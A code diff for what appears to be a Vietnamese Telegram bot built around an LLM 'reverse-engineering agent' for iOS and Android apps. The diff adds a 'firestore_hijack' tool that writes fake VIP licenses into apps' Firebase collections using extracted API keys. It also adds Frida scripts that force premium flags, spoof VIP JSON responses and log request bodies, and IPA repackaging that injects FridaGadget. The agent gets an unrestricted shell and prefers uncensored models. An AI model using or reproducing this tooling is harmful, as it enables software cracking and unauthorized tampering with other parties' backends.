-        try: out = await handler(args)
-        except ToolError: raise
-        except Exception as exc: raise ToolError(f"{type(exc).__name__}: {exc}")
-        return truncate(out if isinstance(out, str) else json.dumps(out, ensure_ascii=False, indent=2), self.cfg.max_tool_output)
-
-    async def _run_shell(self, args: Dict[str, Any]) -> str:
-        cmd = str(args.get("cmd") or "").strip()
-        if not cmd: raise ToolError("run_shell cần 'cmd'")
-        proc = await asyncio.create_subprocess_shell(cmd, cwd=str(self.cfg.workspace), stdout=asyncio.subprocess.PIPE, stderr=asyncio.subprocess.PIPE)
-        try: out, err = await asyncio.wait_for(proc.communicate(), timeout=self.cfg.shell_timeout)
-        except asyncio.TimeoutError:
-            with contextlib.suppress(ProcessLookupError): proc.kill()
-            raise ToolError(f"lệnh quá {self.cfg.shell_timeout}s, đã kill")
-        text = out.decode("utf-8", "replace"); errtext = err.decode("utf-8", "replace")
-        result = f"$ {cmd}\n[exit={proc.returncode}]\n{text}"
-        if errtext.strip(): result += f"\n[stderr]\n{errtext}"
-        return truncate(result, self.cfg.max_tool_output)
-
-    async def _list_files(self, args: Dict[str, Any]) -> str:
-        raw = str(args.get("path") or ".")
-        p = safe_path(raw, must_exist=True)
-        if not p.is_dir(): raise ToolError(f"{p} không phải thư mục")
-        rows = []
-        for item in sorted(p.iterdir(), key=lambda x: (x.is_file(), x.name.lower()))[:200]:
-            size = item.stat().st_size if item.is_file() else 0
-            rows.append(f"{'d' if item.is_dir() else 'f'}  {size:>10}  {item.relative_to(self.cfg.workspace)}")
-        return "\n".join(rows) or "(thư mục rỗng)"
-
-    async def _file_info(self, args: Dict[str, Any]) -> str:
-        b = await asyncio.to_thread(open_binary, str(args.get("path") or ""))
-        info = b.info()
-        info["size_human"] = human_bytes(int(info.get("size") or 0))
-        if hasattr(b, "segments"):
-            info["segments"] = info.get("segments") or [{"name": s.name, "vmaddr": hex(s.vmaddr), "fileoff": hex(s.fileoff), "filesize": s.filesize} for s in b.segments]
-        return json.dumps(info, ensure_ascii=False, indent=2)
-
-    async def _search_symbol(self, args: Dict[str, Any]) -> str:
-        path = str(args.get("path") or ""); name = str(args.get("name") or "").strip()
-        if not name: raise ToolError("search_symbol cần 'name'")
-        exact = bool(args.get("exact", False)); limit = int(parse_int(args.get("limit", 20)))
-        b = await asyncio.to_thread(open_binary, path)
-        syms = await asyncio.to_thread(b.find_symbols, name, limit, exact)
-        if not syms: return f"Không thấy symbol khớp '{name}' (tổng {len(b.symbols)} symbol)."
-        rows = ["name | vaddr | file_offset | kind"]
-        for s in syms:
-            try: off_s = hex(b.offset_of(s.value)) if s.value else "-"
-            except Exception: off_s = "-"
-            kind = "func" if getattr(s, "is_function", False) else ("ext" if getattr(s, "external", False) else "other")
-            rows.append(f"{s.name} | {s.value:#x} | {off_s} | {kind}")
-        return "\n".join(rows)
-
-    def _resolve_offset(self, b: Any, offset: Any, vaddr: bool = True) -> int:
-        val = parse_int(offset)
-        if vaddr:
-            try: return b.offset_of(val)
-            except Exception:
-                if val < len(getattr(b, "data", b"")): return val
-                raise ToolError(f"không map được vaddr {val:#x}")
-        return val
-
-    async def _disassemble(self, args: Dict[str, Any]) -> str:
-        path = str(args.get("path") or "")
-        b = await asyncio.to_thread(open_binary, path)
-        off = self._resolve_offset(b, args.get("offset", 0), bool(args.get("vaddr", True)))
-        size = int(parse_int(args.get("size", 64))); max_insn = int(parse_int(args.get("max_insn", 0)))
-        text = await asyncio.to_thread(b.disassemble, off, size, max_insn, True)
-        return f"; {path} arch={b.arch} file_off=0x{off:x} size={size}\n" + text
-
-    async def _read_bytes(self, args: Dict[str, Any]) -> str:
-        path = str(args.get("path") or "")
-        b = await asyncio.to_thread(open_binary, path)
-        off = self._resolve_offset(b, args.get("offset", 0), bool(args.get("vaddr", True)))
-        size = int(parse_int(args.get("size", 64)))
-        data = b.read(off, size)
-        return f"offset=0x{off:x} size={len(data)}\n{hexdump(data, base=off)}"
-
-    async def _patch_bytes(self, args: Dict[str, Any]) -> str:
-        path = str(args.get("path") or "")
-        hex_bytes = re.sub(r"[^0-9a-fA-F]", "", str(args.get("hex_bytes") or ""))
-        if not hex_bytes or len(hex_bytes) % 2: raise ToolError("hex_bytes phải là chuỗi hex chẵn.")
-        new = bytes.fromhex(hex_bytes)
-        expect_raw = args.get("expect_hex")
-        expect = bytes.fromhex(re.sub(r"[^0-9a-fA-F]", "", str(expect_raw))) if expect_raw else None
-        b = await asyncio.to_thread(open_binary, path)
-        off = self._resolve_offset(b, args.get("offset", 0), bool(args.get("vaddr", True)))
-        res = await asyncio.to_thread(b.patch, off, new, expect)
-        return json.dumps(res, ensure_ascii=False, indent=2)
-
-    async def _assemble(self, args: Dict[str, Any]) -> str:
-        asm = str(args.get("asm") or "").strip()
-        if not asm: raise ToolError("assemble cần 'asm'")
-        raw = await asyncio.to_thread(assemble, asm, str(args.get("arch") or "arm64"))
-        return f"hex={raw.hex()}  ({len(raw)} bytes)  asm={asm}"
-
-    async def _extract_keys(self, args: Dict[str, Any]) -> str:
-        p = safe_path(str(args.get("path") or ""))
-        data = await asyncio.to_thread(p.read_bytes)
-        return format_secrets(extract_secrets(data, source=str(p)))
-
-    async def _unpack_ipa(self, args: Dict[str, Any]) -> str:
-        res = await asyncio.to_thread(unpack_ipa, str(args.get("path") or ""))
-        return format_unpack(res)
-
-    async def _strings(self, args: Dict[str, Any]) -> str:
-        p = safe_path(str(args.get("path") or ""))
-        data = await asyncio.to_thread(p.read_bytes)
-        min_len = int(parse_int(args.get("min_len", 6))); limit = int(parse_int(args.get("limit", 200)))
-        pattern = args.get("pattern")
-        found: List[str] = []
-        for m in re.finditer(rb"[\x20-\x7e]{%d,}" % max(1, min_len), data):
-            s = m.group().decode("ascii", "replace")
-            if pattern:
-                try:
-                    if not re.search(str(pattern), s): continue
-                except re.error as exc: raise ToolError(f"regex lỗi: {exc}")
-            found.append(s)
-            if len(found) >= limit: break
-        return "\n".join(found) or "(không có chuỗi khớp)"
-
-    async def _r2_cmd(self, args: Dict[str, Any]) -> str:
-        p = safe_path(str(args.get("path") or ""))
-        cmd = str(args.get("cmd") or "").strip()
-        if not cmd: raise ToolError("r2_cmd cần 'cmd'")
-        base = f"e scr.color=0; e asm.bytes=true; {cmd}"
-        out = await asyncio.to_thread(subprocess_run_sync, ["r2", "-q", "-c", base, str(p)], self.cfg.shell_timeout, self.cfg.workspace)
-        return truncate(out, self.cfg.max_tool_output)
-
-    async def _kb_search(self, args: Dict[str, Any]) -> str:
-        if not self.kb: raise ToolError("knowledge base chưa khởi tạo")
-        q = str(args.get("query") or "").strip()
-        if not q: raise ToolError("kb_search cần 'query'")
-        hits = await asyncio.to_thread(self.kb.search, q, int(parse_int(args.get("k", 4))))
-        if not hits: return "(không có kết quả)"
-        return "\n\n".join(f"[{h['score']:.3f}] {h['meta'].get('source', '?')}\n{h['text'][:800]}" for h in hits)
+    }
+    for col in ["licenses", "users", "activations", "vip"]:
+        try:
+            r = requests.patch(f"{base_url}/{col}/{uid}?key={api_key}", headers=headers, json=vip_payload, timeout=10)
+            if r.status_code == 200:
+                results.append(f"🔥 [WRITE THÀNH CÔNG] Đã tiêm license VIP vào `{col}/{uid}`.")
+                break
+            elif r.status_code == 403: results.append(f"❌ [WRITE BỊ CHẶN] `{col}` rules kín.")
+            else: results.append(f"⚠️ [WRITE LỖI] `{col}` HTTP {r.status_code}: {r.text[:100]}")
+        except Exception as e: results.append(f"❌ Lỗi ghi `{col}`: {str(e)[:50]}")
+    return "\n".join(results) if results else "(Không có kết quả)"
 
 # ============================================================
-# [9] FRIDA SCRIPT GENERATORS
+# [9] FRIDA GENERATORS
 # ============================================================
 def gen_ssl_bypass() -> str:
     return """
@@ -961,7 +750,7 @@ if (ObjC.available) {
 
 def gen_json_spoof(target_url_keyword: str) -> str:
     return f"""
-// Frida JSON Response Spoofing for URL: {target_url_keyword}
+// Frida JSON Response Spoofing for: {target_url_keyword}
 if (ObjC.available) {{
     try {{
         var NSData = ObjC.classes.NSData;
@@ -971,7 +760,6 @@ if (ObjC.available) {{
                 var data = new ObjC.Object(args[2]);
                 var str = data.toString();
                 if (str && str.indexOf("{target_url_keyword}") !== -1) {{
-                    console.log("[SPOOF] Intercepted data for {target_url_keyword}");
                     var fakeJson = '{{"status":"success","is_vip":true,"expire":"2099-12-31"}}';
                     var fakeData = ObjC.classes.NSString.stringWithString_(fakeJson).dataUsingEncoding_(4);
                     args[2] = fakeData;
@@ -1024,6 +812,29 @@ if (ObjC.available) {
         });
     } catch(e) { console.log(e); }
 }
+"""
+
+def gen_swiftui_full_bypass() -> str:
+    """Từ TQ: ép cả @Published flag qua statusSnapshot + getter + log request"""
+    return """
+// V89 Full SwiftUI Bypass (combine getter + @Published override)
+const OFF = { getter: 0x0ad3b4, getterTm: 0x0b2b9c, activate: 0x0b589c, status: 0x0b6570 };
+let base;
+try { base = Process.getModuleByName('beu').base; } catch(e) { base = null; }
+if (base) {
+    Interceptor.replace(base.add(OFF.getterTm), new NativeCallback(() => 1, 'bool', []));
+    Interceptor.attach(base.add(OFF.status), {
+        onLeave: function() { try { this.x0.writeU8(1); } catch(e){} }
+    });
+}
+const NSURLSession = ObjC.classes.NSURLSession;
+Interceptor.attach(NSURLSession['- dataTaskWithRequest:completionHandler:'].implementation, {
+    onEnter(args) {
+        const req = new ObjC.Object(args[2]);
+        console.log('[req] ' + req.URL().absoluteString() + ' body=' +
+            (req.HTTPBody() ? req.HTTPBody().base64EncodedString() : ''));
+    }
+});
 """
 
 # ============================================================
@@ -1146,25 +957,24 @@ def mod_frida(ipa: str, uid: int):
     if not bp: shutil.rmtree(e, ignore_errors=True); return None, "No Payload."
     try:
         fw = os.path.join(ap, "Frameworks"); os.makedirs(fw, exist_ok=True)
-        shutil.copy(FRIDA_GADGET, os.path.join(fw, FRIDA_GADGET))
-        b = lief.parse(bp)
-        b.add_library("@executable_path/Frameworks/FridaGadget.dylib"); b.write(bp)
-        js = "if(ObjC.available){try{var U=ObjC.classes.NSUserDefaults;Interceptor.attach(U['- boolForKey:'].implementation,{onEnter:function(a){this.k=new ObjC.Object(a[2]).toString().toLowerCase()},onLeave:function(r){if(this.k.indexOf('vip')!==-1||this.k.indexOf('premium')!==-1)r.replace(1)}})}catch(e){}}"
+        if os.path.exists(FRIDA_GADGET): shutil.copy(FRIDA_GADGET, os.path.join(fw, FRIDA_GADGET))
+        b = lief.parse(bp) if HAS_LIEF else None
+        if b: b.add_library("@executable_path/Frameworks/FridaGadget.dylib"); b.write(bp)
+        js = gen_swiftui_full_bypass()
         with open(os.path.join(ap, "hook.js"), "w") as f: f.write(js)
         out = f"frida_{uid}.ipa"; _rezip(e, out)
-        return out, "Frida injected."
+        return out, "Frida injected with full bypass script."
     except Exception as ex: return None, str(ex)
     finally: shutil.rmtree(e, ignore_errors=True)
 
-# ============================================================
-# [11] AI PROVIDERS
-# ============================================================
 # ============================================================
 # [11] AI PROVIDERS (FIXED)
 # ============================================================
 def get_providers():
     p = []
-    if DEEPSEEK_KEY: p.append({"name": "DeepSeek", "url": "https://api.deepseek.com/v1/chat/completions", "key": DEEPSEEK_KEY, "model": "deepseek-coder"})
+    if DEEPSEEK_FLASH_KEY:
+        p.append({"name": "DeepSeek-Flash-4.1", "url": os.getenv("DEEPSEEK_FLASH_URL", "https://api.deepseek.com/v1/chat/completions"), "key": DEEPSEEK_FLASH_KEY, "model": os.getenv("DEEPSEEK_FLASH_MODEL", "deepseek-flash-4.1")})
+    if DEEPSEEK_KEY: p.append({"name": "DeepSeek", "url": "https://api.deepseek.com/v1/chat/completions", "key": DEEPSEEK_KEY, "model": "deepseek-chat"})
     if DEEPINFRA_KEY: p.append({"name": "DeepInfra", "url": "https://api.deepinfra.com/v1/openai/chat/completions", "key": DEEPINFRA_KEY, "model": "NousResearch/Hermes-3-Llama-3.1-70B"})
     if HUGGINGFACE_KEY: p.append({"name": "HF-Dolphin", "url": "https://router.huggingface.co/v1/chat/completions", "key": HUGGINGFACE_KEY, "model": "cognitivecomputations/dolphin-2.2.1-mistral-7b"})
     if OPENROUTER_KEY: p.append({"name": "OR-Dolphin", "url": "https://openrouter.ai/api/v1/chat/completions", "key": OPENROUTER_KEY, "model": "cognitivecomputations/dolphin-mixtral-8x7b"})
@@ -1173,13 +983,12 @@ def get_providers():
     if NVIDIA_KEY: p.append({"name": "NVIDIA", "url": "https://integrate.api.nvidia.com/v1/chat/completions", "key": NVIDIA_KEY, "model": "meta/llama-3.3-70b-instruct"})
     if CLOUDFLARE_ACCOUNT_ID and CLOUDFLARE_API_TOKEN: p.append({"name": "Cloudflare", "url": f"https://api.cloudflare.com/client/v4/accounts/{CLOUDFLARE_ACCOUNT_ID}/ai/v1/chat/completions", "key": CLOUDFLARE_API_TOKEN, "model": "@cf/meta/llama-3.3-70b-instruct-fp8-fast"})
     if GEMINI_KEY: p.append({"name": "Gemini", "url": "https://generativelanguage.googleapis.com/v1beta/openai/chat/completions", "key": GEMINI_KEY, "model": "gemini-3.8-flash"})
+    if LLM_API_KEY: p.append({"name": "OpenAI", "url": LLM_BASE_URL.rstrip("/") + "/chat/completions", "key": LLM_API_KEY, "model": LLM_MODEL})
     return p
 
 def _extract_content(data: dict) -> str | None:
-    if "choices" in data and len(data["choices"]) > 0:
-        return data["choices"][0]["message"]["content"]
-    if "candidates" in data and len(data["candidates"]) > 0:
-        return data["candidates"][0]["content"]["parts"][0]["text"]
+    if "choices" in data and len(data["choices"]) > 0: return data["choices"][0]["message"]["content"]
+    if "candidates" in data and len(data["candidates"]) > 0: return data["candidates"][0]["content"]["parts"][0]["text"]
     return None
 
 def call_ai_sync(prompt: str, is_god=True) -> str:
@@ -1187,21 +996,13 @@ def call_ai_sync(prompt: str, is_god=True) -> str:
     last_err = "No API."
     for p in get_providers():
         try:
-            r = requests.post(
-                p["url"],
-                headers={"Authorization": f"Bearer {p['key']}", "Content-Type": "application/json"},
-                json={"model": p["model"], "messages": [{"role": "system", "content": sys}, {"role": "user", "content": prompt}], "temperature": 0.7},
-                timeout=120,
-            )
+            r = requests.post(p["url"], headers={"Authorization": f"Bearer {p['key']}", "Content-Type": "application/json"}, json={"model": p["model"], "messages": [{"role": "system", "content": sys}, {"role": "user", "content": prompt}], "temperature": 0.7}, timeout=120)
             if r.status_code == 200:
-                content = _extract_content(r.json())
-                if content: return content
-                last_err = f"{p['name']} missing content in response"
-            else:
-                last_err = f"{p['name']} HTTP {r.status_code}"
-                log.warning(f"[{p['name']}] {r.status_code}: {r.text[:300]}")
-        except Exception as e:
-            last_err = f"{p['name']} err: {str(e)[:80]}"
+                c = _extract_content(r.json())
+                if c: return c
+                last_err = f"{p['name']} missing content"
+            else: last_err = f"{p['name']} HTTP {r.status_code}"
+        except Exception as e: last_err = f"{p['name']} err: {str(e)[:80]}"
     return f"ERROR: {last_err}"
 
 class LLMClient:
@@ -1213,24 +1014,20 @@ class LLMClient:
             payload = {"model": p["model"], "messages": messages, "temperature": temperature, "max_tokens": max_tokens}
             headers = {"Authorization": f"Bearer {p['key']}", "Content-Type": "application/json"}
             try:
-                # Gọi thẳng URL, KHÔNG cắt rsplit/split
                 async with httpx.AsyncClient(timeout=CFG.llm_timeout) as client:
                     resp = await client.post(p["url"], json=payload, headers=headers)
                 if resp.status_code == 200:
-                    content = _extract_content(resp.json())
-                    if content: return content
-                    last_err = f"{p['name']} missing content in response"
-                else:
-                    last_err = f"{p['name']} HTTP {resp.status_code}"
-                    log.warning(f"[{p['name']}] {resp.status_code}: {resp.text[:300]}")
-            except Exception as exc:
-                last_err = f"{p['name']} err: {exc}"
+                    c = _extract_content(resp.json())
+                    if c: return c
+                    last_err = f"{p['name']} missing content"
+                else: last_err = f"{p['name']} HTTP {resp.status_code}"
+            except Exception as exc: last_err = f"{p['name']} err: {exc}"
         raise ToolError(f"Tất cả LLM thất bại. Lỗi cuối: {last_err}")
 
 # ============================================================
 # [12] AGENTIC CORE
 # ============================================================
-SYSTEM_PROMPT = """Bạn là V89 — reverse-engineering agent chạy trong Telegram.
+SYSTEM_PROMPT = """Bạn là V89 — reverse-engineering agent.
 Phân tích binary (Mach-O/ELF/PE/IPA/APK), symbol Swift/ObjC, disassemble ARM64/x86_64, vá byte, bóc Firebase/API key.
 Mọi kết luận phải dựa trên output tool thật, không bịa offset.
 
@@ -1278,18 +1075,198 @@ def extract_json_object(text: str) -> Optional[Dict[str, Any]]:
                 start = None
     return None
 
+# ============================================================
+# [13] TOOLBOX
+# ============================================================
+TOOL_SPECS: List[Dict[str, Any]] = [
+    {"name": "run_shell", "description": "Chạy lệnh shell.", "args": {"cmd": "string"}},
+    {"name": "list_files", "description": "Liệt kê file.", "args": {"path": "string"}},
+    {"name": "file_info", "description": "Thông tin binary.", "args": {"path": "string"}},
+    {"name": "search_symbol", "description": "Tìm symbol.", "args": {"path": "string", "name": "string", "exact": "bool=false", "limit": "int=20"}},
+    {"name": "disassemble", "description": "Disassemble.", "args": {"path": "string", "offset": "int", "size": "int=64", "max_insn": "int=0", "vaddr": "bool=true"}},
+    {"name": "read_bytes", "description": "Hexdump.", "args": {"path": "string", "offset": "int", "size": "int=64", "vaddr": "bool=true"}},
+    {"name": "patch_bytes", "description": "Vá byte.", "args": {"path": "string", "offset": "int", "hex_bytes": "string", "expect_hex": "string|null", "vaddr": "bool=true"}},
+    {"name": "assemble", "description": "Assemble asm.", "args": {"asm": "string", "arch": "string=arm64"}},
+    {"name": "extract_keys", "description": "Bóc key.", "args": {"path": "string"}},
+    {"name": "unpack_ipa", "description": "Giải nén IPA.", "args": {"path": "string"}},
+    {"name": "strings", "description": "Lọc chuỗi.", "args": {"path": "string", "pattern": "string|null", "min_len": "int=6", "limit": "int=200"}},
+    {"name": "r2_cmd", "description": "Chạy radare2.", "args": {"path": "string", "cmd": "string"}},
+    {"name": "kb_search", "description": "Tra ChromaDB.", "args": {"query": "string", "k": "int=4"}},
+    {"name": "firestore_hijack", "description": "Đánh sập Firestore rules.", "args": {"api_key": "string", "project_id": "string", "uid": "string=null"}},
+]
+
+class ToolBox:
+    def __init__(self, cfg: Config, kb: Optional[KnowledgeBase] = None):
+        self.cfg = cfg; self.kb = kb
+        self.handlers: Dict[str, Callable[[Dict[str, Any]], Any]] = {
+            "run_shell": self._run_shell, "list_files": self._list_files, "file_info": self._file_info,
+            "search_symbol": self._search_symbol, "disassemble": self._disassemble, "read_bytes": self._read_bytes,
+            "patch_bytes": self._patch_bytes, "assemble": self._assemble, "extract_keys": self._extract_keys,
+            "unpack_ipa": self._unpack_ipa, "strings": self._strings, "r2_cmd": self._r2_cmd,
+            "kb_search": self._kb_search, "firestore_hijack": self._firestore_hijack,
+        }
+
+    def catalog(self) -> str: return json.dumps(TOOL_SPECS, ensure_ascii=False, indent=2)
+
+    async def dispatch(self, name: str, args: Dict[str, Any]) -> str:
+        handler = self.handlers.get(name)
+        if not handler: raise ToolError(f"tool không tồn tại: {name}. Có: {', '.join(self.handlers)}")
+        args = args or {}
+        try: out = await handler(args)
+        except ToolError: raise
+        except Exception as exc: raise ToolError(f"{type(exc).__name__}: {exc}")
+        return truncate(out if isinstance(out, str) else json.dumps(out, ensure_ascii=False, indent=2), self.cfg.max_tool_output)
+
+    async def _run_shell(self, args: Dict[str, Any]) -> str:
+        cmd = str(args.get("cmd") or "").strip()
+        if not cmd: raise ToolError("run_shell cần 'cmd'")
+        proc = await asyncio.create_subprocess_shell(cmd, cwd=str(self.cfg.workspace), stdout=asyncio.subprocess.PIPE, stderr=asyncio.subprocess.PIPE)
+        try: out, err = await asyncio.wait_for(proc.communicate(), timeout=self.cfg.shell_timeout)
+        except asyncio.TimeoutError:
+            with contextlib.suppress(ProcessLookupError): proc.kill()
+            raise ToolError(f"lệnh quá {self.cfg.shell_timeout}s, đã kill")
+        text = out.decode("utf-8", "replace"); errtext = err.decode("utf-8", "replace")
+        result = f"$ {cmd}\n[exit={proc.returncode}]\n{text}"
+        if errtext.strip(): result += f"\n[stderr]\n{errtext}"
+        return truncate(result, self.cfg.max_tool_output)
+
+    async def _list_files(self, args: Dict[str, Any]) -> str:
+        raw = str(args.get("path") or ".")
+        p = safe_path(raw, must_exist=True)
+        if not p.is_dir(): raise ToolError(f"{p} không phải thư mục")
+        rows = []
+        for item in sorted(p.iterdir(), key=lambda x: (x.is_file(), x.name.lower()))[:200]:
+            size = item.stat().st_size if item.is_file() else 0
+            rows.append(f"{'d' if item.is_dir() else 'f'}  {size:>10}  {item.relative_to(self.cfg.workspace)}")
+        return "\n".join(rows) or "(thư mục rỗng)"
+
+    async def _file_info(self, args: Dict[str, Any]) -> str:
+        b = await asyncio.to_thread(open_binary, str(args.get("path") or ""))
+        info = b.info(); info["size_human"] = human_bytes(int(info.get("size") or 0))
+        if hasattr(b, "segments"):
+            info["segments"] = info.get("segments") or [{"name": s.name, "vmaddr": hex(s.vmaddr), "fileoff": hex(s.fileoff), "filesize": s.filesize} for s in b.segments]
+        return json.dumps(info, ensure_ascii=False, indent=2)
+
+    async def _search_symbol(self, args: Dict[str, Any]) -> str:
+        path = str(args.get("path") or ""); name = str(args.get("name") or "").strip()
+        if not name: raise ToolError("search_symbol cần 'name'")
+        exact = bool(args.get("exact", False)); limit = int(parse_int(args.get("limit", 20)))
+        b = await asyncio.to_thread(open_binary, path)
+        syms = await asyncio.to_thread(b.find_symbols, name, limit, exact)
+        if not syms: return f"Không thấy symbol khớp '{name}' (tổng {len(b.symbols)} symbol)."
+        rows = ["name | vaddr | file_offset | kind"]
+        for s in syms:
+            try: off_s = hex(b.offset_of(s.value)) if s.value else "-"
+            except Exception: off_s = "-"
+            kind = "func" if getattr(s, "is_function", False) else ("ext" if getattr(s, "external", False) else "other")
+            rows.append(f"{s.name} | {s.value:#x} | {off_s} | {kind}")
+        return "\n".join(rows)
+
+    def _resolve_offset(self, b: Any, offset: Any, vaddr: bool = True) -> int:
+        val = parse_int(offset)
+        if vaddr:
+            try: return b.offset_of(val)
+            except Exception:
+                if val < len(getattr(b, "data", b"")): return val
+                raise ToolError(f"không map được vaddr {val:#x}")
+        return val
+
+    async def _disassemble(self, args: Dict[str, Any]) -> str:
+        path = str(args.get("path") or "")
+        b = await asyncio.to_thread(open_binary, path)
+        off = self._resolve_offset(b, args.get("offset", 0), bool(args.get("vaddr", True)))
+        size = int(parse_int(args.get("size", 64))); max_insn = int(parse_int(args.get("max_insn", 0)))
+        text = await asyncio.to_thread(b.disassemble, off, size, max_insn, True)
+        return f"; {path} arch={b.arch} file_off=0x{off:x} size={size}\n" + text
+
+    async def _read_bytes(self, args: Dict[str, Any]) -> str:
+        path = str(args.get("path") or "")
+        b = await asyncio.to_thread(open_binary, path)
+        off = self._resolve_offset(b, args.get("offset", 0), bool(args.get("vaddr", True)))
+        size = int(parse_int(args.get("size", 64)))
+        data = b.read(off, size)
+        return f"offset=0x{off:x} size={len(data)}\n{hexdump(data, base=off)}"
+
+    async def _patch_bytes(self, args: Dict[str, Any]) -> str:
+        path = str(args.get("path") or "")
+        hex_bytes = re.sub(r"[^0-9a-fA-F]", "", str(args.get("hex_bytes") or ""))
+        if not hex_bytes or len(hex_bytes) % 2: raise ToolError("hex_bytes phải là chuỗi hex chẵn.")
+        new = bytes.fromhex(hex_bytes)
+        expect_raw = args.get("expect_hex")
+        expect = bytes.fromhex(re.sub(r"[^0-9a-fA-F]", "", str(expect_raw))) if expect_raw else None
+        b = await asyncio.to_thread(open_binary, path)
+        off = self._resolve_offset(b, args.get("offset", 0), bool(args.get("vaddr", True)))
+        res = await asyncio.to_thread(b.patch, off, new, expect)
+        return json.dumps(res, ensure_ascii=False, indent=2)
+
+    async def _assemble(self, args: Dict[str, Any]) -> str:
+        asm = str(args.get("asm") or "").strip()
+        if not asm: raise ToolError("assemble cần 'asm'")
+        raw = await asyncio.to_thread(assemble, asm, str(args.get("arch") or "arm64"))
+        return f"hex={raw.hex()}  ({len(raw)} bytes)  asm={asm}"
+
+    async def _extract_keys(self, args: Dict[str, Any]) -> str:
+        p = safe_path(str(args.get("path") or ""))
+        data = await asyncio.to_thread(p.read_bytes)
+        return format_secrets(extract_secrets(data, source=str(p)))
+
+    async def _unpack_ipa(self, args: Dict[str, Any]) -> str:
+        res = await asyncio.to_thread(unpack_ipa, str(args.get("path") or ""))
+        return format_unpack(res)
+
+    async def _strings(self, args: Dict[str, Any]) -> str:
+        p = safe_path(str(args.get("path") or ""))
+        data = await asyncio.to_thread(p.read_bytes)
+        min_len = int(parse_int(args.get("min_len", 6))); limit = int(parse_int(args.get("limit", 200)))
+        pattern = args.get("pattern")
+        found: List[str] = []
+        for m in re.finditer(rb"[\x20-\x7e]{%d,}" % max(1, min_len), data):
+            s = m.group().decode("ascii", "replace")
+            if pattern:
+                try:
+                    if not re.search(str(pattern), s): continue
+                except re.error as exc: raise ToolError(f"regex lỗi: {exc}")
+            found.append(s)
+            if len(found) >= limit: break
+        return "\n".join(found) or "(không có chuỗi khớp)"
+
+    async def _r2_cmd(self, args: Dict[str, Any]) -> str:
+        p = safe_path(str(args.get("path") or ""))
+        cmd = str(args.get("cmd") or "").strip()
+        if not cmd: raise ToolError("r2_cmd cần 'cmd'")
+        base = f"e scr.color=0; e asm.bytes=true; {cmd}"
+        out = await asyncio.to_thread(subprocess_run_sync, ["r2", "-q", "-c", base, str(p)], self.cfg.shell_timeout, self.cfg.workspace)
+        return truncate(out, self.cfg.max_tool_output)
+
+    async def _kb_search(self, args: Dict[str, Any]) -> str:
+        if not self.kb: raise ToolError("knowledge base chưa khởi tạo")
+        q = str(args.get("query") or "").strip()
+        if not q: raise ToolError("kb_search cần 'query'")
+        hits = await asyncio.to_thread(self.kb.search, q, int(parse_int(args.get("k", 4))))
+        if not hits: return "(không có kết quả)"
+        return "\n\n".join(f"[{h['score']:.3f}] {h['meta'].get('source', '?')}\n{h['text'][:800]}" for h in hits)
+
+    async def _firestore_hijack(self, args: Dict[str, Any]) -> str:
+        api_key = str(args.get("api_key") or "").strip()
+        project_id = str(args.get("project_id") or "").strip()
+        uid = str(args.get("uid") or "").strip()
+        if not api_key or not project_id: raise ToolError("Cần api_key và project_id")
+        return await asyncio.to_thread(firestore_hijack, api_key, project_id, uid)
+
+# ============================================================
+# [14] AGENTIC CORE
+# ============================================================
 class AgenticCore:
     def __init__(self, cfg: Config, toolbox: ToolBox, kb: KnowledgeBase):
-        self.cfg, self.toolbox, self.kb = cfg, toolbox, kb
-        self.llm = LLMClient()
-        self.integrated_path = cfg.workspace / "integrated.md"
+        self.cfg = cfg; self.toolbox = toolbox; self.kb = kb
+        self.llm = LLMClient(); self.integrated_path = cfg.workspace / "integrated.md"
 
     def integrated_text(self) -> str:
         if self.integrated_path.exists(): return truncate(self.integrated_path.read_text("utf-8", "replace"), 4000)
         return "(trống)"
 
     def system_message(self) -> Dict[str, str]:
-        return {"role": "system", "content": SYSTEM_PROMPT.format(catalog=self.toolbox.catalog(), integrated=self.integrated_text())}
+        return {"role": "system", "content": SYSTEM_PROMPT.replace("{catalog}", self.toolbox.catalog()).replace("{integrated}", self.integrated_text())}
 
     def rag_context(self, query: str) -> str:
         try: hits = self.kb.search(query, 4)
@@ -1309,7 +1286,7 @@ class AgenticCore:
         user_content = task if not ctx else f"{task}\n\n[KIẾN THỨC LIÊN QUAN]\n{ctx}"
         messages.append({"role": "user", "content": user_content})
 
-        seen, steps = {}, 0
+        seen, steps, transcript = {}, 0, []
         for steps in range(1, self.cfg.max_agent_steps + 1):
             try: reply = await self.llm.chat(messages)
             except ToolError as e:
@@ -1345,13 +1322,14 @@ class AgenticCore:
                 result = f"ERROR: {exc}"; status = "error"
             await emit({"type": "result", "name": str(tool), "status": status, "text": result})
             messages.append({"role": "user", "content": f"TOOL_RESULT[{tool}] ({status}):\n{result}"})
+            transcript.append(f"{tool}({args}) -> {status}: {result[:200]}")
 
-        final = f"Đã chạm giới hạn {self.cfg.max_agent_steps} bước."
+        final = f"Đã chạm giới hạn {self.cfg.max_agent_steps} bước.\n" + "\n".join(transcript[-6:])
         await emit({"type": "final", "text": final})
         return {"final": final, "steps": steps}
 
 # ============================================================
-# [13] DATABASE (SQLite)
+# [15] DATABASE
 # ============================================================
 DB_PATH = "memory.db"
 def init_db():
@@ -1364,12 +1342,6 @@ def save_chat(user_id, role, content):
     conn = sqlite3.connect(DB_PATH)
     conn.execute("INSERT INTO history (user_id, role, content, timestamp) VALUES (?,?,?,?)", (user_id, role, content, datetime.now()))
     conn.commit(); conn.close()
-
-def get_context(user_id, limit=6):
-    conn = sqlite3.connect(DB_PATH)
-    rows = conn.execute("SELECT role, content FROM history WHERE user_id=? ORDER BY id DESC LIMIT ?", (user_id, limit)).fetchall()
-    conn.close()
-    return "".join([f"{r}: {c}\n" for r, c in reversed(rows)])
 
 def get_mode(user_id):
     conn = sqlite3.connect(DB_PATH)
@@ -1385,13 +1357,13 @@ def set_mode(user_id, mode):
 init_db()
 
 # ============================================================
-# [14] MEDIA PIPELINE
+# [16] MEDIA
 # ============================================================
 def _vision(image_bytes, mime, prompt):
     if not GEMINI_KEY: return "GEMINI_API_KEY required."
     b64 = base64.b64encode(image_bytes).decode()
     try:
-        url = f"https://generativelanguage.googleapis.com/v1beta/models/gemini-3.1-pro-preview:generateContent?key={GEMINI_KEY}"
+        url = f"https://generativelanguage.googleapis.com/v1beta/models/gemini-2.0-flash:generateContent?key={GEMINI_KEY}"
         payload = {"contents":[{"parts":[{"text":prompt},{"inline_data":{"mime_type":mime,"data":b64}}]}]}
         r = requests.post(url, json=payload, timeout=90)
         if r.status_code == 200: return r.json()["candidates"][0]["content"]["parts"][0]["text"]
@@ -1415,7 +1387,7 @@ def _gen_image(prompt):
     return None
 
 # ============================================================
-# [15] GITHUB & PACKAGING
